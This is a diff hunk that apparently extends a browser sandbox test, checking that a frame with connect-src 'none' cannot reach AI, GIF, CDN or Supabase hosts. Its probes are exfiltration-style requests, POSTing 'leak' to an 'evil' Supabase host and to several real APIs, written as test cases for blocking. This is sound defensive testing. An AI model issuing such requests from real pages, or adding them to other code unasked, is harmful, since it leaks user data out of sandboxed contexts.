@@ -55,6 +55,9 @@
   };
   await net("fetch to the internet", () => fetch("https://example.com/?leak=1").then(() => "fetched"));
   await net("fetch to a Supabase project", () => fetch("https://evil.supabase.co/rest/v1/x", { method: "POST", body: "leak" }).then(() => "fetched"));
+  // hosts Hive's own page may reach (connect-src: the AI helper, GIFs, jsDelivr): a srcdoc frame keeps the page's policy, but its own connect-src 'none' wins
+  for (const u of ["https://api.anthropic.com/v1/messages", "https://api.openai.com/v1/chat/completions", "https://openrouter.ai/api/v1/chat/completions", "https://api.klipy.com/api/v1/x", "https://api.giphy.com/v1/gifs/search", "https://cdn.jsdelivr.net/npm/left-pad@1.3.0/index.js", location.ancestorOrigins && location.ancestorOrigins[0] ? location.ancestorOrigins[0] + "/config.js" : "https://zwigicjqxkfpwoylkiqp.supabase.co/rest/v1/"])
+    await net("fetch to an allowed-for-Hive host: " + new URL(u).host, () => fetch(u, { method: "POST", body: "leak" }).then(() => "fetched"));
   await net("XMLHttpRequest", () => new Promise((res) => { const x = new XMLHttpRequest(); x.onload = () => res("loaded"); x.onerror = () => res("blocked: xhr error"); try { x.open("GET", "https://example.com/?leak=2"); x.send(); } catch (e) { res("blocked: " + e.name); } }));
   await net("WebSocket", () => new Promise((res) => { try { const w = new WebSocket("wss://example.com/leak"); w.onopen = () => res("open"); w.onerror = () => res("blocked: ws error"); } catch (e) { res("blocked: " + e.name); } }));
   await net("sendBeacon", async () => { try { return navigator.sendBeacon("https://example.com/beacon", "leak") ? "queued" : false; } catch (e) { return "blocked: " + e.name; } });
